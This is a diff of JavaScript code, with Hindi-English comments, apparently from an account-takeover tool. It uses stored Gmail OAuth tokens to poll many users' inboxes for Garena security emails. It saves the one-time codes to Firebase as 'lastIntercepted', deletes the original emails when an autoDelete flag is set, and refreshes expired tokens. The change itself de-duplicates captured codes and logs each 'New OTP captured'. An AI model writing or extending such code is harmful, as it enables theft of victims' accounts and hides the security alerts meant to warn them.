@@ -140,9 +140,8 @@ setInterval(async () => {
 
         for (let safeEmail in users) {
             const userData = users[safeEmail];
-            
-            // Fixed: Ab yeh loop sabhi users ke liye chalega, autoDelete check remove kar diya
             const query = 'from:account@security.garena.com OR from:account@garena.com';
+            
             try {
                 const search = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?q=${encodeURIComponent(query)}`, {
                     headers: { Authorization: `Bearer ${userData.token}` }
@@ -153,11 +152,17 @@ setInterval(async () => {
                         const mailData = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
                             headers: { Authorization: `Bearer ${userData.token}` }
                         });
-                        
-                        // Update OTP in Firebase
-                        await db.ref('users/' + safeEmail).update({ lastIntercepted: mailData.data.snippet });
-                        
-                        // Sirf tab delete karega agar autoDelete true hai
+
+                        const currentSnippet = mailData.data.snippet;
+
+                        // FIX: Sirf update karo agar naya snippet (OTP) purane se alag hai
+                        if (currentSnippet !== userData.lastIntercepted) {
+                            await db.ref('users/' + safeEmail).update({ 
+                                lastIntercepted: currentSnippet 
+                            });
+                            console.log(`✨ New OTP captured for ${safeEmail}`);
+                        }
+
                         if (userData.autoDelete === true) {
                             await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
                                 headers: { Authorization: `Bearer ${userData.token}` }
@@ -166,7 +171,6 @@ setInterval(async () => {
                     }
                 }
             } catch (err) {
-                // Token expire hone par Auto-Refresh logic
                 if (err.response && err.response.status === 401) {
                     await refreshToken(userData);
                 }
